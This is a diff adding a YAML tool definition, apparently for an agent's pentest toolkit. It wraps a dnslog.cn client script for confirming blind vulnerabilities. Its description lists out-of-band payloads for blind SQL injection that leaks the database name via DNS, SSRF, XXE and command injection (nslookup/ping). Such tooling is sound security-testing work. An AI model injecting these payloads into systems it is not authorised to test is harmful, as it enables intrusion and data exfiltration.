@@ -1,0 +1,48 @@
+name: "dnslog"
+command: "python3"
+args:
+  - "-c"
+  - "import sys\nimport requests\nimport json\nimport time\nimport os\nimport tempfile\n\nif len(sys.argv) < 2:\n    sys.stderr.write(\"Error: Missing operation type argument (get_domain or get_records)\\n\")\n    sys.exit(1)\n\noperation = sys.argv[1]\nbase_url = \"http://dnslog.cn\"\n\n# Use a temporary file to store Cookie\ncookie_file = os.path.join(tempfile.gettempdir(), \"dnslog_cookie.txt\")\n\n# Create session to maintain Cookie\nsession = requests.Session()\n\n# If Cookie file exists, load Cookie\ntry:\n    if os.path.exists(cookie_file):\n        with open(cookie_file, 'r') as f:\n            for line in f:\n                if 'PHPSESSID' in line:\n                    session.cookies.set('PHPSESSID', line.strip().split('=')[1])\nexcept:\n    pass\n\ntry:\n    if operation == \"get_domain\":\n        # Get temporary domain (this will set Cookie)\n        response = session.get(f\"{base_url}/getdomain.php\", timeout=10)\n        response.raise_for_status()\n        domain = response.text.strip().rstrip('%')\n        \n        # Save Cookie to file\n        try:\n            with open(cookie_file, 'w') as f:\n                for cookie in session.cookies:\n                    f.write(f\"{cookie.name}={cookie.value}\\n\")\n        except:\n            pass\n        \n        if domain:\n            result = {\n                \"status\": \"success\",\n                \"domain\": domain,\n                \"message\": f\"Successfully obtained temporary domain: {domain}\",\n                \"usage\": f\"Use this domain for DNS query testing, e.g.: nslookup {domain} or ping http://{domain}\",\n                \"note\": \"The domain is valid for 24 hours; please check records promptly\"\n            }\n            print(json.dumps(result, ensure_ascii=False, indent=2))\n        else:\n            print(json.dumps({\n                \"status\": \"error\",\n                \"message\": \"Failed to obtain domain, please try again later\"\n            }, ensure_ascii=False, indent=2))\n            sys.exit(1)\n    \n    elif operation == \"get_records\":\n        # Get DNS query records\n        if len(sys.argv) < 3:\n            sys.stderr.write(\"Error: get_records operation requires a domain argument\\n\")\n            sys.exit(1)\n        \n        domain = sys.argv[2]\n        wait_time = int(sys.argv[3]) if len(sys.argv) > 3 and sys.argv[3] else 0\n        \n        # If wait time is specified, wait first\n        if wait_time > 0:\n            print(f\"Waiting {wait_time} seconds before querying records...\", file=sys.stderr)\n            time.sleep(wait_time)\n        \n        # Load Cookie (if exists)\n        try:\n            if os.path.exists(cookie_file):\n                with open(cookie_file, 'r') as f:\n                    for line in f:\n                        if 'PHPSESSID' in line:\n                            session.cookies.set('PHPSESSID', line.strip().split('=')[1])\n        except:\n            pass\n        \n        response = session.get(f\"{base_url}/getrecords.php\", params={\"t\": domain}, timeout=10)\n        response.raise_for_status()\n        records_text = response.text.strip().rstrip('%')\n        \n        if records_text and records_text != \"[]\" and records_text.strip():\n            # Try to parse as JSON (if returned in JSON format)\n            try:\n                records = json.loads(records_text)\n                if isinstance(records, list) and len(records) > 0:\n                    result = {\n                        \"status\": \"success\",\n                        \"domain\": domain,\n                        \"record_count\": len(records),\n                        \"records\": records,\n                        \"message\": f\"Found {len(records)} DNS query records\"\n                    }\n                    print(json.dumps(result, ensure_ascii=False, indent=2))\n                else:\n                    result = {\n                        \"status\": \"no_records\",\n                        \"domain\": domain,\n                        \"records\": [],\n                        \"message\": \"No DNS query records available; target may not have triggered a DNS query yet\"\n                    }\n                    print(json.dumps(result, ensure_ascii=False, indent=2))\n            except json.JSONDecodeError:\n                # If not JSON, split by line\n                records = [line.strip() for line in records_text.split(\"\\n\") if line.strip() and line.strip() != \"[]\"]\n                if records:\n                    result = {\n                        \"status\": \"success\",\n                        \"domain\": domain,\n                        \"record_count\": len(records),\n                        \"records\": records,\n                        \"message\": f\"Found {len(records)} DNS query records\"\n                    }\n                    print(json.dumps(result, ensure_ascii=False, indent=2))\n                else:\n                    result = {\n                        \"status\": \"no_records\",\n                        \"domain\": domain,\n                        \"records\": [],\n                        \"message\": \"No DNS query records available\"\n                    }\n                    print(json.dumps(result, ensure_ascii=False, indent=2))\n        else:\n            result = {\n                \"status\": \"no_records\",\n                \"domain\": domain,\n                \"records\": [],\n                \"message\": \"No DNS query records available; target may not have triggered a DNS query yet\"\n            }\n            print(json.dumps(result, ensure_ascii=False, indent=2))\n    \n    else:\n        sys.stderr.write(f\"Error: Unknown operation type '{operation}', supported operations: get_domain, get_records\\n\")\n        sys.exit(1)\n\nexcept requests.RequestException as e:\n    error_result = {\n        \"status\": \"error\",\n        \"message\": f\"Request failed: {str(e)}\",\n        \"suggestion\": \"Please check network connection or try again later\"\n    }\n    print(json.dumps(error_result, ensure_ascii=False, indent=2))\n    sys.exit(1)\nexcept Exception as e:\n    error_result = {\n        \"status\": \"error\",\n        \"message\": f\"Execution error: {str(e)}\"\n    }\n    print(json.dumps(error_result, ensure_ascii=False, indent=2))\n    sys.exit(1)\n"
+enabled: false
+short_description: "DNSlog tool for blind injection, SSRF, XXE, and other non-reflected vulnerability verification"
+description: |
+  DNSlog is a DNS query record tool implemented via the dnslog.cn service. It is primarily used to verify non-reflected vulnerabilities such as blind injection, SSRF, XXE, command injection, etc.
+
+  **Main Features:**
+  - Obtain temporary domain: Generate a unique temporary domain for DNS query testing
+  - Query DNS records: Check if any DNS query requests have reached this domain
+  - Support wait time: Can wait for a specified duration before querying, useful for asynchronous vulnerability verification
+
+  **Use Cases:**
+  - **Blind SQL Injection Testing**: Use DNS queries in SQL injection payloads to confirm successful injection
+    - Example: `SELECT LOAD_FILE(CONCAT('\\',(SELECT database()),'.xxx.dnslog.cn\\abc'))`
+  - **SSRF Vulnerability Verification**: Confirm SSRF vulnerability existence via DNS query
+    - Example: `http://target.com/api?url=http://xxx.dnslog.cn`
+  - **XXE Vulnerability Verification**: Trigger DNS queries via external entity references
+    - Example: `<!ENTITY xxe SYSTEM "http://xxx.dnslog.cn">`
+  - **Command Injection Testing**: Use DNS queries in command injection payloads
+    - Example: `nslookup xxx.dnslog.cn` or `ping xxx.dnslog.cn`
+  - **Non-reflected Vulnerability Verification**: Any scenario requiring confirmation that the target executed a specific operation
+
+  **Workflow:**
+  1. Use `operation=get_domain` to obtain a temporary domain (e.g., `abc123.dnslog.cn`)
+  2. Inject this domain into the target system via appropriate payloads
+  3. Wait for the target to execute DNS queries (use `wait_time` if needed)
+  4. Use `operation=get_records` with the temporary domain to check for DNS query records
+
+  **Notes:**
+  - The temporary domain is valid for 24 hours; please verify records promptly
+  - If no records are returned, it may indicate:
+    - Target did not trigger a DNS query
+    - Network issues or firewall blocking
+    - Vulnerability does not exist
+  - Ensure the target system has internet access and can resolve DNS queries
+
+  **Example Commands:**
+  ```bash
+  # Obtain temporary domain
+  python3 dnslog.py get_domain
+
+  # Query DNS records (with 5-second wait)
+  python3 dnslog.py get_records abc123.dnslog.cn 5
+  ```
